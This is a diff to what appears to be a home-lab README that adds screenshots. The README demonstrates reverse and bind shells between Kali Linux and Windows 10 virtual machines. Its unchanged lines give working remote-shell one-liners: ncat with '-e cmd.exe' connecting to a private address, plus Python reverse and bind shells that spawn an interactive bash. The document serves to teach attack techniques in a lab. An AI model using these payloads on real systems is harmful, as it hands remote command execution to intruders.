@@ -36,40 +36,66 @@ Last thing is to make sure to install/download netcat which is nc.exe, if you ha
   ```bash
   nc -lvp 8080
   ```
+  <img width="975" height="469" alt="image" src="https://github.com/user-attachments/assets/db26cd2d-12fc-46e9-acf9-3de4a6648216" />
+
 * **Windows Payload:**
   ```cmd
   "C:\Program Files (x86)\Nmap\ncat.exe" 10.0.2.15 8080 -e cmd.exe
   ```
+<img width="975" height="469" alt="image" src="https://github.com/user-attachments/assets/a41cbc4e-acc6-480b-b8e8-d6a1be0f1d26" />
+Output
+<img width="975" height="463" alt="image" src="https://github.com/user-attachments/assets/1b305b64-4d89-4d55-a5fe-52c29e91b932" />
+
 
 ### 2. Reverse Shell: Kali Linux Target ➜ Windows 10 Attacker
 * **Windows Listener:**
   ```cmd
   ncat -lvp 8080
   ```
+  <img width="975" height="464" alt="image" src="https://github.com/user-attachments/assets/422748b7-f2da-4bef-ad62-e193a557a409" />
+
 * **Kali Python Payload:**
   ```bash
   python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.2.4",8080));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);p=subprocess.call(["/bin/bash","-i"])'
   ```
+  <img width="975" height="469" alt="image" src="https://github.com/user-attachments/assets/eaea1e13-1e4d-4903-b6a6-acc6be0fc410" />
+
+## Output
+<img width="975" height="471" alt="image" src="https://github.com/user-attachments/assets/86280167-1672-40ee-a65f-253ba97a6d8a" />
+<img width="975" height="468" alt="image" src="https://github.com/user-attachments/assets/d24aa75e-3996-4488-850f-a664eeae5d42" />
+<img width="975" height="467" alt="image" src="https://github.com/user-attachments/assets/6c8e951d-6d2a-4aad-83f3-19578e72cdf8" />
+<img width="975" height="468" alt="image" src="https://github.com/user-attachments/assets/9b9cc98c-5a54-4e1e-91bf-2b4c850ec31d" />
+
 
 ### 3. Bind Shell: Windows 10 Target ⬅ Kali Linux Attacker
 * **Windows Listener (Bound to port 8080):**
   ```cmd
   "C:\Program Files (x86)\Nmap\ncat.exe" -lvp 8080 -e cmd.exe
   ```
+  <img width="975" height="466" alt="image" src="https://github.com/user-attachments/assets/bb0fc223-0459-4ac8-bfc9-675164ca00d6" />
+
 * **Kali Connection:**
   ```bash
   ncat 10.0.2.4 8080
   ```
+  <img width="975" height="463" alt="image" src="https://github.com/user-attachments/assets/8730e6e8-75a1-4e33-94f7-1a086ea7115b" />
+
 
 ### 4. Bind Shell: Kali Linux Target ⬅ Windows 10 Attacker
 * **Kali Python Listener (Bound to port 4444):**
   ```bash
   python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.bind(("0.0.0.0",4444));s.listen(1);c,a=s.accept();os.dup2(c.fileno(),0);os.dup2(c.fileno(),1);os.dup2(c.fileno(),2);p=subprocess.call(["/bin/bash","-i"])'
   ```
+  <img width="975" height="464" alt="image" src="https://github.com/user-attachments/assets/3d0c20e0-6b00-43f9-9302-45d6eccbb616" />
+
 * **Windows PowerShell Connection:**
   ```powershell
   ncat 10.0.2.15 4444
   ```
+<img width="975" height="465" alt="image" src="https://github.com/user-attachments/assets/d86424ac-ebed-4c9f-a521-6ddf7b85334f" />
+Result
+<img width="975" height="451" alt="image" src="https://github.com/user-attachments/assets/cde42d6d-5475-4173-9e82-2f7557088266" />
+
 
 ---
 
